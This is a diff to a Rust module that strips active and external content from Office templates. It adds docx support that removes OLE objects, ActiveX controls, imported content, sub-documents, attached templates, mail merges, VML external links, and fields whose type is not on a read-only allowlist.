@@ -4,6 +4,11 @@
 //! what refers to them. A part with nothing to remove stays byte for byte; in one with something,
 //! everything else stays as it was. Relationships the output drops for its own reasons (a deck's,
 //! to the template's slides, C60) go the same way, unreported.
+//!
+//! A docx template's parts are read the same way, with WordprocessingML's and VML's vocabulary
+//! (C70): objects and controls in `w:object` and `w:pict`, imported content and sub-documents,
+//! fields whose type isn't allowed (each keeping its result), `w:hyperlink` and VML links, and the
+//! settings' attached template, mail merge and `w:updateFields`.
 
 use std::collections::{HashMap, HashSet};
 use std::ops::Range;
@@ -14,7 +19,7 @@ use quick_xml::NsReader;
 use quick_xml::events::Event;
 use quick_xml::name::ResolveResult;
 
-use crate::dom::{self, Error, MAIN_A, MAIN_P, PACKAGE_RELS, REL_NS};
+use crate::dom::{self, Error, MAIN_A, MAIN_P, MAIN_W, PACKAGE_RELS, REL_NS};
 use crate::template::{self, Invalid, Relationship, Template};
 
 const MC: &str = "http://schemas.openxmlformats.org/markup-compatibility/2006";
@@ -25,6 +30,73 @@ const VML_OFFICE: &str = "urn:schemas-microsoft-com:office:office";
 const STRICT_P: &str = "http://purl.oclc.org/ooxml/presentationml/main";
 const STRICT_A: &str = "http://purl.oclc.org/ooxml/drawingml/main";
 const STRICT_REL_NS: &str = "http://purl.oclc.org/ooxml/officeDocument/relationships";
+/// Strict WordprocessingML, read like the Transitional one (C70).
+const STRICT_W: &str = "http://purl.oclc.org/ooxml/wordprocessingml/main";
+/// VML, which Word writes inline in its parts (C70).
+const VML: &str = "urn:schemas-microsoft-com:vml";
+/// The field types that stay (§10.4, C70), sorted for a binary search: they only read the
+/// document, its properties, the clock or the user's name, number things or format a result.
+const FIELDS: [&str; 59] = [
+    "=",
+    "ADVANCE",
+    "AUTHOR",
+    "AUTONUM",
+    "AUTONUMLGL",
+    "AUTONUMOUT",
+    "BARCODE",
+    "BIDIOUTLINE",
+    "COMMENTS",
+    "COMPARE",
+    "CREATEDATE",
+    "DATE",
+    "DISPLAYBARCODE",
+    "DOCPROPERTY",
+    "DOCVARIABLE",
+    "EDITTIME",
+    "EQ",
+    "FILENAME",
+    "FILESIZE",
+    "FORMCHECKBOX",
+    "FORMDROPDOWN",
+    "FORMTEXT",
+    "GOTOBUTTON",
+    "HYPERLINK",
+    "IF",
+    "INDEX",
+    "INFO",
+    "KEYWORDS",
+    "LASTSAVEDBY",
+    "LISTNUM",
+    "NOTEREF",
+    "NUMCHARS",
+    "NUMPAGES",
+    "NUMWORDS",
+    "PAGE",
+    "PAGEREF",
+    "PRINTDATE",
+    "QUOTE",
+    "REF",
+    "REVNUM",
+    "SAVEDATE",
+    "SECTION",
+    "SECTIONPAGES",
+    "SEQ",
+    "SET",
+    "STYLEREF",
+    "SUBJECT",
+    "SYMBOL",
+    "TA",
+    "TC",
+    "TEMPLATE",
+    "TIME",
+    "TITLE",
+    "TOA",
+    "TOC",
+    "USERADDRESS",
+    "USERINITIALS",
+    "USERNAME",
+    "XE",
+];
 /// The hyperlink relationship type, Transitional and Strict, compared exactly: a type that only
 /// ends like one isn't one.
 const HYPERLINK: [&str; 2] = [
@@ -64,6 +136,20 @@ pub enum Removed {
     Hyperlink { target: String },
     /// A hyperlink action that runs something rather than navigating.
     Action { action: String },
+    /// A field whose type isn't allowed: its type as written, empty when computed by a nested
+    /// field or missing (C70).
+    Field { kind: String },
+    /// Content Word imports on open (`w:altChunk`).
+    Imported,
+    /// A sub-document (`w:subDoc`).
+    SubDocument,
+    /// An attached template (`w:attachedTemplate`): its target.
+    AttachedTemplate { target: String },
+    /// A mail merge, with its data source, connection string and query.
+    MailMerge,
+    /// A VML image or fill read from a location rather than the package (`src`, `o:href`): the
+    /// location.
+    LinkedImage { target: String },
 }
 
 /// A template part without its active and external content.
@@ -83,13 +169,17 @@ pub struct Part {
 /// `name` from `template`, without active or external content (§10.4), and without the
 /// relationships `dropped` names, which the output removes for its own reasons, with what refers to
 /// them as with external content. Those aren't reported, unless §10.4 removes them whatever refers
-/// to them (an external target, an object's type, a destination §4.5 refuses).
+/// to them (an external target, an object's type, a destination §4.5 refuses). The relationships
+/// `released` names go unreported whatever their type: only content the output removed (a docx
+/// template's body, C70) referred to them.
 pub fn part(
     template: &Template,
     name: &str,
     dropped: &dyn Fn(&Relationship) -> bool,
+    released: &dyn Fn(&Relationship) -> bool,
 ) -> Result<Part, Invalid> {
     let relationships = template.relationships(name)?;
+    let released: Vec<bool> = relationships.iter().map(released).collect();
     let unchanged = |relationships| {
         Ok(Part {
             relationships,
@@ -101,18 +191,24 @@ pub fn part(
     // Relationships that go whatever refers to them: by type, or because the output drops them,
     // which goes the same way but unreported. Then hyperlinks, which go if anything but a hyperlink
     // refers to them; and embedded data, which goes unless something kept refers to it.
-    let by_type: Vec<bool> = relationships.iter().map(removable).collect();
+    let by_type: Vec<bool> = relationships
+        .iter()
+        .zip(&released)
+        .map(|(r, &released)| !released && removable(r))
+        .collect();
     let by_output: Vec<bool> = relationships
         .iter()
         .zip(&by_type)
-        .map(|(r, &by_type)| !by_type && dropped(r))
+        .zip(&released)
+        .map(|((r, &by_type), &released)| released || (!by_type && dropped(r)))
         .collect();
     let mut removable = ids(&relationships, &by_type);
     let silent = ids(&relationships, &by_output);
     let hyperlinks: HashSet<&str> = relationships
         .iter()
-        .filter(|r| is_hyperlink(r) && !removable.contains(r.id.trim()))
-        .map(|r| r.id.trim())
+        .zip(&released)
+        .filter(|(r, released)| !**released && is_hyperlink(r) && !removable.contains(r.id.trim()))
+        .map(|(r, _)| r.id.trim())
         .collect();
     let text = if is_xml(template, name) {
         let data = template.part(name).unwrap_or_default();
@@ -146,16 +242,69 @@ pub fn part(
         }
     }
 
-    // OLE objects (the graphic frame holding one), ActiveX controls and actions that run
-    // something, each once: these are reported, and what they refer to goes with them.
+    // OLE objects (the graphic frame holding one, or in docx the `w:object` or `w:pict`), ActiveX
+    // controls, actions that run something, and in docx imported content, sub-documents, an
+    // attached template and a mail merge, each once: these are reported, and what they refer to
+    // goes with them.
+    // Each id's first relationship, looked up once per reference: a hostile part may repeat an
+    // element as often as §12.1 allows.
+    let mut targets: HashMap<&str, &str> = HashMap::new();
+    for relationship in &relationships {
+        targets
+            .entry(relationship.id.trim())
+            .or_insert(&relationship.target);
+    }
+    let target = |node: &Node| {
+        node.refs
+            .iter()
+            .find_map(|(_, id)| targets.get(id.as_str()))
+            .map(|target| target.to_string())
+            .unwrap_or_default()
+    };
     let mut reported: Vec<(usize, Removed)> = Vec::new();
     let mut roots: HashSet<usize> = HashSet::new();
     for (index, node) in nodes.iter().enumerate() {
+        let container = extents.object[index].filter(|&c| c != index);
+        let held = |c: usize| {
+            nodes[c].is_w("object")
+                || (nodes[c].is_w("pict") && (node.is_o("OLEObject") || node.is_w("control")))
+        };
+        let control = |c: usize| {
+            if extents.control[c] {
+                Removed::ActiveX
+            } else {
+                Removed::OleObject
+            }
+        };
         let found = if node.is_p("oleObj") {
             let frame = extents.frame[index].unwrap_or(index);
             Some((extents.of(frame), Removed::OleObject))
         } else if node.is_p("control") {
             Some((extents.of(index), Removed::ActiveX))
+        } else if node.is_w("object")
+            || (node.is_w("pict") && (extents.control[index] || extents.ole[index]))
+        {
+            Some((extents.of(index), control(index)))
+        } else if node.is_o("OLEObject")
+            || node.is_w("objectEmbed")
+            || node.is_w("objectLink")
+            || node.is_w("control")
+        {
+            // Inside a `w:object`, or a `w:pict` it makes an object, the container is reported.
+            match container.filter(|&c| held(c)) {
+                Some(_) => None,
+                None if node.is_w("control") => Some((extents.of(index), Removed::ActiveX)),
+                None => Some((extents.of(index), Removed::OleObject)),
+            }
+        } else if node.is_w("altChunk") {
+            Some((extents.of(index), Removed::Imported))
+        } else if node.is_w("subDoc") {
+            Some((extents.of(index), Removed::SubDocument))
+        } else if node.is_w("attachedTemplate") {
+            let target = target(node);
+            Some((extents.of(index), Removed::AttachedTemplate { target }))
+        } else if node.is_w("mailMerge") {
+            Some((extents.of(index), Removed::MailMerge))
         } else if let Some(action) = node.action.as_deref().filter(|a| !navigates(a)) {
             let action = action.to_string();
             Some((extents.of(index), Removed::Action { action }))
@@ -169,10 +318,55 @@ pub fn part(
         }
     }
     let in_reported = mark(&nodes, &roots);
+    // Reported in document order with the objects: only those not inside one.
+    reported.retain(|(root, _)| !nodes[*root].parent.is_some_and(|p| in_reported[p]));
+    // Fields and VML locations, reported once per alternate (below).
+    let mut branched: Vec<(usize, Removed)> = Vec::new();
 
-    // What refers to a removed relationship: a picture's blip loses the attribute naming it (so
-    // does the root, which can't go); anything else is removed.
+    // VML locations: a hyperlink §4.5 refuses, and an image or fill read from outside the package,
+    // lose their attribute (C70).
     let mut strip: HashMap<usize, HashSet<String>> = HashMap::new();
+    for (index, node) in nodes.iter().enumerate() {
+        if in_reported[index] {
+            continue;
+        }
+        for (key, link) in &node.links {
+            let what = match link {
+                Link::Href(target) if !destination_allowed(target) => Removed::Hyperlink {
+                    target: target.clone(),
+                },
+                Link::Href(_) => continue,
+                Link::Source(target) => Removed::LinkedImage {
+                    target: target.clone(),
+                },
+            };
+            strip.entry(index).or_default().insert(key.clone());
+            branched.push((index, what));
+        }
+    }
+
+    // Fields whose type isn't allowed keep their result (C70); the settings' links to an attached
+    // template's styles and updating on open go unreported, as does each field's `w:dirty`.
+    let fields = fields(&nodes).map_err(|why| Invalid(format!("{why} in `{name}`")))?;
+    for (anchor, kind) in fields.refused {
+        if !in_reported[anchor] {
+            branched.push((anchor, Removed::Field { kind }));
+        }
+    }
+    roots.extend(fields.roots);
+    reported.extend(once_per_alternate(&nodes, branched));
+    for (index, node) in nodes.iter().enumerate() {
+        if node.is_w("linkStyles") || node.is_w("updateFields") {
+            roots.insert(index);
+        }
+        if let Some(key) = &node.dirty {
+            strip.entry(index).or_default().insert(key.clone());
+        }
+    }
+
+    // What refers to a removed relationship: a picture's blip (and in docx a VML image or fill)
+    // loses the attribute naming it, as does a `w:hyperlink`, which keeps its runs, and the root,
+    // which can't go; anything else is removed.
     for (index, node) in nodes.iter().enumerate() {
         if in_reported[index] {
             continue;
@@ -187,8 +381,13 @@ pub fn part(
             continue;
         }
         let root = extents.of(index);
-        if node.is_a("blip") || nodes[root].parent.is_none() {
-            strip.insert(index, keys);
+        if node.is_a("blip")
+            || node.is_v("imagedata")
+            || node.is_v("fill")
+            || node.is_w("hyperlink")
+            || nodes[root].parent.is_none()
+        {
+            strip.entry(index).or_default().extend(keys);
         } else {
             roots.insert(root);
         }
@@ -274,10 +473,11 @@ pub fn part(
         })
         .collect();
 
-    // One report per object or action, and one per removed relationship that isn't one's.
+    // One report per object, action, field or VML location, in document order, and one per
+    // removed relationship that isn't one's.
+    reported.sort_by_key(|(index, _)| *index);
     let mut removed: Vec<Removed> = reported
         .into_iter()
-        .filter(|(root, _)| !nodes[*root].parent.is_some_and(|p| in_reported[p]))
         .map(|(_, what)| what)
         .take(REPORTED)
         .collect();
@@ -297,6 +497,12 @@ pub fn part(
             Removed::ActiveX
         } else if kind.eq_ignore_ascii_case("webextension") {
             Removed::AddIn
+        } else if kind.eq_ignore_ascii_case("aFChunk") {
+            Removed::Imported
+        } else if kind.eq_ignore_ascii_case("subDocument") {
+            Removed::SubDocument
+        } else if kind.eq_ignore_ascii_case("attachedTemplate") {
+            Removed::AttachedTemplate { target: target() }
         } else if kind.eq_ignore_ascii_case("vmlDrawing") && !relationship.external {
             // A legacy drawing of the objects and controls, which are reported themselves.
             continue;
@@ -318,13 +524,31 @@ pub fn part(
         });
     }
 
+    // A refused simple field is replaced by its content, unless it goes whole.
+    let unwrap: Vec<usize> = fields
+        .unwrap
+        .into_iter()
+        .filter(|&index| !inside[index])
+        .collect();
+    for index in &unwrap {
+        strip.remove(index);
+    }
     let xml = match &text {
-        Some(text) if !roots.is_empty() || !strip.is_empty() => {
+        Some(text) if !roots.is_empty() || !strip.is_empty() || !unwrap.is_empty() => {
             let mut edits: Vec<(Range<usize>, Vec<u8>)> = roots
                 .iter()
                 .filter(|&&root| !nodes[root].parent.is_some_and(|p| inside[p]))
                 .map(|&root| (nodes[root].span.clone(), Vec::new()))
                 .collect();
+            for &index in &unwrap {
+                let node = &nodes[index];
+                if node.close >= node.span.end {
+                    edits.push((node.span.clone(), Vec::new()));
+                } else {
+                    edits.push((node.open.clone(), Vec::new()));
+                    edits.push((node.close..node.span.end, Vec::new()));
+                }
+            }
             for (index, keys) in &strip {
                 let open = nodes[*index].open.clone();
                 let tag = without_attributes(&text[open.clone()], keys)
@@ -375,9 +599,17 @@ fn removable(relationship: &Relationship) -> bool {
         return !destination_allowed(&relationship.target);
     }
     relationship.external
-        || ["oleObject", "control", "vmlDrawing", "webextension"]
-            .iter()
-            .any(|k| kind.eq_ignore_ascii_case(k))
+        || [
+            "oleObject",
+            "control",
+            "vmlDrawing",
+            "webextension",
+            "aFChunk",
+            "subDocument",
+            "attachedTemplate",
+        ]
+        .iter()
+        .any(|k| kind.eq_ignore_ascii_case(k))
 }
 
 /// The ids of the relationships `flags` marks, trimmed, as references compare them. An Id-less
@@ -485,6 +717,33 @@ struct Node {
     key: Option<String>,
     /// A hyperlink's action (`ppaction://…`), if it has one.
     action: Option<String>,
+    /// Where its end tag starts: its span's end when it has none.
+    close: usize,
+    /// A field's instruction: the text of a `w:instrText` or `w:delInstrText`, or a
+    /// `w:fldSimple`'s `w:instr` (C70).
+    instruction: Option<String>,
+    /// A `w:fldChar`'s kind.
+    field: Option<FieldChar>,
+    /// The qualified name of a field character's or a simple field's `w:dirty`.
+    dirty: Option<String>,
+    /// A VML element's locations: each attribute's qualified name and what it names (C70).
+    links: Vec<(String, Link)>,
+}
+
+#[derive(Debug, Clone, Copy, PartialEq, Eq)]
+enum FieldChar {
+    Begin,
+    Separate,
+    End,
+}
+
+/// A location a VML attribute names.
+#[derive(Debug, Clone)]
+enum Link {
+    /// A shape's hyperlink (`href`).
+    Href(String),
+    /// An image or fill read from a location (`src`, `o:href`).
+    Source(String),
 }
 
 impl Node {
@@ -502,8 +761,32 @@ impl Node {
         self.name == name && (self.namespace == MAIN_A || self.namespace == STRICT_A)
     }
 
+    /// A WordprocessingML element, Transitional or Strict.
+    fn is_w(&self, name: &str) -> bool {
+        self.name == name && (self.namespace == MAIN_W || self.namespace == STRICT_W)
+    }
+
+    /// A VML element.
+    fn is_v(&self, name: &str) -> bool {
+        self.name == name && self.namespace == VML
+    }
+
+    /// A VML Office element.
+    fn is_o(&self, name: &str) -> bool {
+        self.name == name && self.namespace == VML_OFFICE
+    }
+
+    /// An element that is a hyperlink: DrawingML's, and in docx `w:hyperlink` (C70).
     fn is_hyperlink(&self) -> bool {
-        self.is_a("hlinkClick") || self.is_a("hlinkHover") || self.is_a("hlinkMouseOver")
+        self.is_a("hlinkClick")
+            || self.is_a("hlinkHover")
+            || self.is_a("hlinkMouseOver")
+            || self.is_w("hyperlink")
+    }
+
+    /// A field instruction's text element.
+    fn is_instruction_text(&self) -> bool {
+        self.is_w("instrText") || self.is_w("delInstrText")
     }
 }
 
@@ -548,9 +831,16 @@ fn nodes(text: &[u8]) -> Result<Vec<Node>, Error> {
                         name.as_str(),
                         "hlinkClick" | "hlinkHover" | "hlinkMouseOver"
                     );
+                let word = namespace == MAIN_W || namespace == STRICT_W;
+                let vml = namespace == VML;
+                let text = word && (name == "instrText" || name == "delInstrText");
                 let mut refs = Vec::new();
                 let mut key = None;
                 let mut action = None;
+                let mut instruction = None;
+                let mut field = None;
+                let mut dirty = None;
+                let mut links = Vec::new();
                 for attribute in start.attributes() {
                     let attribute = attribute.map_err(|e| Error::Malformed(e.to_string()))?;
                     let qualified = attribute.key.as_ref();
@@ -579,8 +869,32 @@ fn nodes(text: &[u8]) -> Result<Vec<Node>, Error> {
                         if !id.is_empty() {
                             refs.push((qualified.to_string(), id));
                         }
+                    } else if word
+                        && (attribute_namespace == MAIN_W || attribute_namespace == STRICT_W)
+                    {
+                        match (name.as_str(), local) {
+                            ("fldChar", "fldCharType") => {
+                                field = match value()?.trim() {
+                                    "begin" => Some(FieldChar::Begin),
+                                    "separate" => Some(FieldChar::Separate),
+                                    "end" => Some(FieldChar::End),
+                                    _ => None,
+                                };
+                            }
+                            ("fldSimple", "instr") => instruction = Some(value()?),
+                            ("fldChar" | "fldSimple", "dirty") => {
+                                dirty = Some(qualified.to_string());
+                            }
+                            _ => {}
+                        }
+                    } else if vml && attribute_namespace == VML_OFFICE && local == "href" {
+                        links.push((qualified.to_string(), Link::Source(value()?)));
                     } else if attribute_namespace.is_empty() {
-                        if hyperlink && local == "action" {
+                        if vml && local == "href" {
+                            links.push((qualified.to_string(), Link::Href(value()?)));
+                        } else if vml && local == "src" {
+                            links.push((qualified.to_string(), Link::Source(value()?)));
+                        } else if hyperlink && local == "action" {
                             action = Some(value()?);
                         } else if matches!(
                             (namespace.as_str(), name.as_str(), local),
@@ -601,6 +915,11 @@ fn nodes(text: &[u8]) -> Result<Vec<Node>, Error> {
                     refs,
                     key,
                     action,
+                    close: after,
+                    instruction: text.then(String::new).or(instruction),
+                    field,
+                    dirty,
+                    links,
                 });
                 if matches!(event, Event::Start(_)) {
                     open.push(nodes.len() - 1);
@@ -611,6 +930,7 @@ fn nodes(text: &[u8]) -> Result<Vec<Node>, Error> {
                     .pop()
                     .ok_or_else(|| Error::Malformed("unbalanced end tag".into()))?;
                 nodes[index].span.end = after;
+                nodes[index].close = before;
             }
             // As dom reads parts: nothing but whitespace, comments and processing instructions
             // outside the root element.
@@ -625,6 +945,23 @@ fn nodes(text: &[u8]) -> Result<Vec<Node>, Error> {
             }
             Event::CData(_) | Event::GeneralRef(_) if open.is_empty() => {
                 return Err(Error::Malformed("has text outside its root element".into()));
+            }
+            // A field instruction's text, as Word reads it: references decoded (C70).
+            Event::Text(text) => {
+                if let Some(instruction) = instruction_of(&mut nodes, &open) {
+                    instruction.push_str(&text.xml10_content());
+                }
+            }
+            Event::CData(data) => {
+                if let Some(instruction) = instruction_of(&mut nodes, &open) {
+                    instruction.push_str(data);
+                }
+            }
+            Event::GeneralRef(reference) => {
+                let character = dom::reference(reference)?;
+                if let Some(instruction) = instruction_of(&mut nodes, &open) {
+                    instruction.push(character);
+                }
             }
             Event::DocType(_) => return Err(Error::Dtd),
             Event::Eof => break,
@@ -641,6 +978,17 @@ fn nodes(text: &[u8]) -> Result<Vec<Node>, Error> {
     Ok(nodes)
 }
 
+/// The instruction the innermost open element collects, if it is a field instruction's text.
+fn instruction_of<'n>(nodes: &'n mut [Node], open: &[usize]) -> Option<&'n mut String> {
+    let &index = open.last()?;
+    let node = &mut nodes[index];
+    if node.is_instruction_text() {
+        node.instruction.as_mut()
+    } else {
+        None
+    }
+}
+
 /// What removing each element takes with it, found in one pass (parents come before children):
 /// the animations or transition it is part of; then the extension it is in, at any depth (an
 /// extension is optional, its content isn't); the graphic frame whose payload it is (a graphic
@@ -649,8 +997,14 @@ fn nodes(text: &[u8]) -> Result<Vec<Node>, Error> {
 struct Extents {
     /// The nearest `p:timing` or `p:transition`, the element included.
     animation: Vec<Option<usize>>,
-    /// The nearest `p:graphicFrame`, the element included.
+    /// The nearest graphic frame (`p:graphicFrame`, or `w:drawing` in docx), the element included.
     frame: Vec<Option<usize>>,
+    /// The nearest `w:object` or `w:pict`, the element included (C70).
+    object: Vec<Option<usize>>,
+    /// Whether a `w:object` or `w:pict` holds a `w:control`, which makes it an ActiveX control, or
+    /// an `o:OLEObject`, which makes a `w:pict` an OLE object.
+    control: Vec<bool>,
+    ole: Vec<bool>,
     /// What an element takes with it through extensions, graphics and alternates.
     climb: Vec<usize>,
 }
@@ -660,6 +1014,9 @@ impl Extents {
         let mut extents = Extents {
             animation: vec![None; nodes.len()],
             frame: vec![None; nodes.len()],
+            object: vec![None; nodes.len()],
+            control: vec![false; nodes.len()],
+            ole: vec![false; nodes.len()],
             climb: vec![0; nodes.len()],
         };
         // The nearest extension (`p:ext` or `a:ext` in an extension list), the element included.
@@ -671,11 +1028,20 @@ impl Extents {
             } else {
                 parent.and_then(|p| extents.animation[p])
             };
-            extents.frame[index] = if node.is_p("graphicFrame") {
+            extents.frame[index] = if node.is_p("graphicFrame") || node.is_w("drawing") {
                 Some(index)
             } else {
                 parent.and_then(|p| extents.frame[p])
             };
+            extents.object[index] = if node.is_w("object") || node.is_w("pict") {
+                Some(index)
+            } else {
+                parent.and_then(|p| extents.object[p])
+            };
+            if let Some(container) = parent.and_then(|p| extents.object[p]) {
+                extents.control[container] |= node.is_w("control");
+                extents.ole[container] |= node.is_o("OLEObject");
+            }
             let in_list =
                 parent.is_some_and(|p| nodes[p].is_p("extLst") || nodes[p].is_a("extLst"));
             extension[index] = if in_list && (node.is_p("ext") || node.is_a("ext")) {
@@ -702,6 +1068,270 @@ impl Extents {
     /// What removing `index` takes with it.
     fn of(&self, index: usize) -> usize {
         self.climb[self.animation[index].unwrap_or(index)]
+    }
+}
+
+/// `found` (element, report), without the reports of all but one branch of each
+/// `mc:AlternateContent`: its branches show the same content, so the branch with the most reports
+/// stands for it (the first, on a tie) (C70).
+fn once_per_alternate(nodes: &[Node], found: Vec<(usize, Removed)>) -> Vec<(usize, Removed)> {
+    // The nearest branch each element is in.
+    let mut branch: Vec<Option<usize>> = vec![None; nodes.len()];
+    for (index, node) in nodes.iter().enumerate() {
+        branch[index] = if node.is(MC, "Choice") || node.is(MC, "Fallback") {
+            Some(index)
+        } else {
+            node.parent.and_then(|p| branch[p])
+        };
+    }
+    let mut counts: HashMap<usize, usize> = HashMap::new();
+    for (index, _) in &found {
+        if let Some(b) = branch[*index] {
+            *counts.entry(b).or_default() += 1;
+        }
+    }
+    // For each alternate, its branch with the most reports, the first on a tie (branches come in
+    // document order).
+    let mut chosen: HashMap<usize, (usize, usize)> = HashMap::new();
+    let mut branches: Vec<usize> = counts.keys().copied().collect();
+    branches.sort_unstable();
+    for b in branches {
+        let alternate = nodes[b].parent.unwrap_or(b);
+        let count = counts[&b];
+        let best = chosen.entry(alternate).or_insert((b, count));
+        if count > best.1 {
+            *best = (b, count);
+        }
+    }
+    found
+        .into_iter()
+        .filter(|(index, _)| {
+            branch[*index].is_none_or(|b| chosen[&nodes[b].parent.unwrap_or(b)].0 == b)
+        })
+        .collect()
+}
+
+/// What the field pass finds (§10.4, C70).
+#[derive(Default)]
+struct Fields {
+    /// Each refused field that is reported: where it starts, and its type as written (empty when
+    /// computed or missing).
+    refused: Vec<(usize, String)>,
+    /// The elements removed with refused complex fields: their field characters and instructions.
+    roots: Vec<usize>,
+    /// The refused simple fields, replaced by their content.
+    unwrap: Vec<usize>,
+}
+
+/// A complex field still open in its story.
+struct Open {
+    begin: usize,
+    separate: Option<usize>,
+    instruction: String,
+    /// A nested field began before the instruction had a word: the type is computed.
+    computed: bool,
+    /// A field nested in the instruction was refused.
+    holds_refused: bool,
+}
+
+/// Matches each story's complex fields (the part, and each `w:txbxContent`, on its own) and
+/// refuses those whose type isn't allowed, with the fields that hold a refused one or whose type is
+/// computed. A refused field's characters, instruction texts and the runs wholly inside its
+/// instruction go; its result stays. One walk in document order, then one sweep over the refused
+/// instructions, which don't overlap: linear in the part (§12.1).
+fn fields(nodes: &[Node]) -> Result<Fields, String> {
+    const UNBALANCED: &str = "has field characters that don't balance";
+    // The story each element is in: its nearest `w:txbxContent`, else the part (usize::MAX).
+    let mut story = vec![usize::MAX; nodes.len()];
+    let mut stacks: HashMap<usize, Vec<Open>> = HashMap::new();
+    let mut found = Fields::default();
+    // Each outermost refused complex field: its begin, separate (or end) and end.
+    let mut spans: Vec<(usize, usize, usize)> = Vec::new();
+    for (index, node) in nodes.iter().enumerate() {
+        story[index] = if node.is_w("txbxContent") {
+            index
+        } else {
+            node.parent.map_or(usize::MAX, |p| story[p])
+        };
+        if node.is_w("fldSimple") {
+            let instruction = node.instruction.as_deref().unwrap_or_default();
+            if !allowed_field(instruction) {
+                found.unwrap.push(index);
+                // In an open field's instruction it is part of that field; else reported.
+                let open = stacks.get_mut(&story[index]).and_then(|s| s.last_mut());
+                match open {
+                    Some(open) if open.separate.is_none() => open.holds_refused = true,
+                    _ => found
+                        .refused
+                        .push((index, field_type(instruction).to_string())),
+                }
+            }
+        } else if node.is_instruction_text() {
+            let open = stacks.get_mut(&story[index]).and_then(|s| s.last_mut());
+            if let Some(open) = open.filter(|open| open.separate.is_none()) {
+                open.instruction
+                    .push_str(node.instruction.as_deref().unwrap_or_default());
+            }
+        } else if node.is_w("fldChar") {
+            let stack = stacks.entry(story[index]).or_default();
+            match node.field {
+                Some(FieldChar::Begin) => {
+                    if let Some(open) = stack.last_mut()
+                        && open.separate.is_none()
+                        && open.instruction.trim().is_empty()
+                    {
+                        open.computed = true;
+                    }
+                    stack.push(Open {
+                        begin: index,
+                        separate: None,
+                        instruction: String::new(),
+                        computed: false,
+                        holds_refused: false,
+                    });
+                }
+                Some(FieldChar::Separate) => match stack.last_mut() {
+                    Some(open) if open.separate.is_none() => open.separate = Some(index),
+                    _ => return Err(UNBALANCED.into()),
+                },
+                Some(FieldChar::End) => {
+                    let field = stack.pop().ok_or(UNBALANCED)?;
+                    let refused =
+                        field.computed || field.holds_refused || !allowed_field(&field.instruction);
+                    match stack.last_mut() {
+                        // Nested in an instruction: it goes with the field it is part of.
+                        Some(outer) if outer.separate.is_none() => {
+                            outer.holds_refused |= refused;
+                        }
+                        _ if refused => {
+                            let kind = if field.computed {
+                                String::new()
+                            } else {
+                                field_type(&field.instruction).to_string()
+                            };
+                            found.refused.push((field.begin, kind));
+                            spans.push((field.begin, field.separate.unwrap_or(index), index));
+                        }
+                        _ => {}
+                    }
+                }
+                None => {}
+            }
+        }
+    }
+    if stacks.values().any(|stack| !stack.is_empty()) {
+        return Err(UNBALANCED.into());
+    }
+    // A field in another's result is recorded first: order them by where they start.
+    found.refused.sort_by_key(|(index, _)| *index);
+    spans.sort_by_key(|(begin, _, _)| *begin);
+    for &(begin, until, end) in &spans {
+        found.roots.extend([begin, until, end]);
+    }
+    // Between a refused field's begin and its separator: its instruction texts, nested field
+    // characters, and the runs wholly there.
+    let mut spans = spans.into_iter().peekable();
+    for (index, node) in nodes.iter().enumerate() {
+        while spans
+            .next_if(|&(_, until, _)| nodes[until].span.start <= node.span.start)
+            .is_some()
+        {}
+        let Some(&(begin, until, _)) = spans.peek() else {
+            break;
+        };
+        let (from, to) = (nodes[begin].span.start, nodes[until].span.start);
+        let wholly = node.is_w("r") && node.span.end <= to;
+        if node.span.start > from && (wholly || node.is_instruction_text() || node.is_w("fldChar"))
+        {
+            found.roots.push(index);
+        }
+    }
+    Ok(found)
+}
+
+/// A field instruction's type: its first word, up to whitespace, `\` or `"`; `=` for a formula.
+fn field_type(instruction: &str) -> &str {
+    let instruction = instruction.trim_start();
+    if instruction.starts_with('=') {
+        return "=";
+    }
+    instruction
+        .split(|c: char| c.is_whitespace() || c == '\\' || c == '"')
+        .next()
+        .unwrap_or_default()
+}
+
+/// Whether a field stays (§10.4, C70): its type is on the list, compared without ASCII case, and a
+/// `HYPERLINK`'s destination is one §4.5 allows, or it has none and a `\l` location.
+fn allowed_field(instruction: &str) -> bool {
+    let kind = field_type(instruction).to_ascii_uppercase();
+    if FIELDS.binary_search(&kind.as_str()).is_err() {
+        return false;
+    }
+    if kind != "HYPERLINK" {
+        return true;
+    }
+    let rest = &instruction.trim_start()["HYPERLINK".len()..];
+    let mut arguments = field_arguments(rest).into_iter();
+    let (mut destination, mut location) = (None, false);
+    while let Some((argument, switch)) = arguments.next() {
+        if switch {
+            // These take an argument.
+            let lower = argument.to_ascii_lowercase();
+            if matches!(
+                lower.as_str(),
+                "\\l" | "\\o" | "\\t" | "\\*" | "\\@" | "\\#"
+            ) {
+                let value = arguments.next();
+                location |= lower == "\\l" && value.is_some();
+            }
+        } else if destination.is_none() {
+            destination = Some(argument);
+        }
+    }
+    match destination {
+        Some(destination) => destination_allowed(&destination),
+        None => location,
+    }
+}
+
+/// A field instruction's arguments, each with whether it is a switch (`\` and one character other
+/// than `\`). A quoted argument may hold `\"` and `\\`, which stand for `"` and `\`.
+fn field_arguments(text: &str) -> Vec<(String, bool)> {
+    let mut arguments = Vec::new();
+    let mut chars = text.chars().peekable();
+    loop {
+        while chars.next_if(|c| c.is_whitespace()).is_some() {}
+        let Some(first) = chars.next() else {
+            return arguments;
+        };
+        let mut argument = String::new();
+        if first == '"' {
+            while let Some(c) = chars.next() {
+                match c {
+                    '"' => break,
+                    '\\' => {
+                        if let Some(next) = chars.next_if(|&n| n == '"' || n == '\\') {
+                            argument.push(next);
+                        } else {
+                            argument.push(c);
+                        }
+                    }
+                    _ => argument.push(c),
+                }
+            }
+            arguments.push((argument, false));
+        } else {
+            argument.push(first);
+            while let Some(c) = chars.next_if(|c| !c.is_whitespace()) {
+                argument.push(c);
+            }
+            let mut letters = argument.chars();
+            let switch = first == '\\'
+                && argument.chars().count() == 2
+                && letters.nth(1).is_some_and(|c| c != '\\');
+            arguments.push((argument, switch));
+        }
     }
 }
 
@@ -764,7 +1394,7 @@ mod tests {
 
     /// `name` without active or external content, the output dropping nothing of its own.
     fn part(template: &Template, name: &str) -> Result<Part, Invalid> {
-        super::part(template, name, &|_| false)
+        super::part(template, name, &|_| false, &|_| false)
     }
 
     /// A package whose layout is `xml` with `rels` (each id, type's last segment, target, external).
@@ -853,7 +1483,7 @@ mod tests {
             ],
         );
         let slides = |r: &Relationship| r.kind.ends_with("/slide");
-        let part = super::part(&template, LAYOUT, &slides).unwrap();
+        let part = super::part(&template, LAYOUT, &slides, &|_| false).unwrap();
         assert_eq!(ids(&part), ["rId1"]);
         assert_eq!(
             part.removed,
@@ -874,7 +1504,7 @@ mod tests {
         assert!(!rels.contains("click.wav"), "{rels}");
 
         // Dropping nothing, only the external relationship goes.
